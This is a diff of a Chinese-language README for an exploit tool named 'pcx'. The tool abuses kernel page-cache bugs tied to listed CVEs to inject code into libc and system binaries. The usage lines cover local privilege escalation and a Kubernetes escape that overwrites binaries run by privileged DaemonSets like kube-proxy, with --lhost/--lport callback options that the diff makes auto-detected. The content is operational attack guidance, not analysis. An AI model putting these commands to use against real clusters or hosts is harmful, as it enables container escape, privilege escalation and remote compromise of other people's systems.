@@ -33,7 +33,7 @@ sh build.sh
 ./pcx inject  [--lhost IP] [--lport 4444] [--max 254] [--backend auto|dirtywrap|afalg|dirtyfrag]
 ./pcx restore [--backend auto|dirtywrap|afalg|dirtyfrag] [--clean CLEAN_LIBC]
 ./pcx lpe     [--target PATH] [--backend auto|dirtywrap|afalg|dirtyfrag] [--no-exec] [--restore]
-./pcx k8s     [--target PATH]... [--lhost IP] [--lport 4444] [--max 16] [--backend auto|dirtywrap|afalg|dirtyfrag] [--restore]
+./pcx k8s     [--target PATH]... [--lhost IP] [--lport PORT] [--max 16] [--backend auto|dirtywrap|afalg|dirtyfrag] [--restore]
 ```
 
 - `probe`：只读探测 libc 布局和各后端是否可用（dirtywrap = CVE-2026-145930，afalg = CVE-2026-31431，dirtyfrag = CVE-2026-43284）。
@@ -59,9 +59,11 @@ quit                 退出（退出前自动还原 read() 代码）
 思路参考 [Percivalll/Copy-Fail-CVE-2026-31431-Kubernetes-PoC](https://github.com/Percivalll/Copy-Fail-CVE-2026-31431-Kubernetes-PoC)：特权 DaemonSet（kube-proxy、监控 agent、CNI 等）的镜像如果和你的 pod 共用镜像层，它周期执行的二进制就在共享 page cache 里。
 
 ```sh
-./pcx k8s --lhost <攻击 pod IP> --lport 4444 [--target PATH]... [--backend auto|dirtywrap|afalg|dirtyfrag]
+./pcx k8s [--target PATH]... [--backend auto|dirtywrap|afalg|dirtyfrag]
 ./pcx k8s --restore
 ```
+
+`--lhost` 不指定时自动探测当前容器/pod 的 IPv4（优先 `eth*` 等网卡），`--lport` 不指定时自动绑定一个空闲端口，日志里会打印实际使用的 `lhost`/`lport`；也可以显式指定。
 
 - `pcx probe` 会识别当前环境：在 K8s pod 里显示 `environment : kubernetes pod (namespace=... serviceaccount=present apiserver=...)` 并列出存在的 DaemonSet 目标，非 K8s 容器显示 `not kubernetes`。
 - 默认目标：`/usr/sbin/ipset`、`/usr/sbin/nft`、`/usr/sbin/xtables-legacy-multi`、`/usr/sbin/xtables-nft-multi`（kube-proxy 按 ipvs / iptables 模式调用）；`--target` 可指定特权 DaemonSet 会执行的其他 ELF 二进制，可重复。
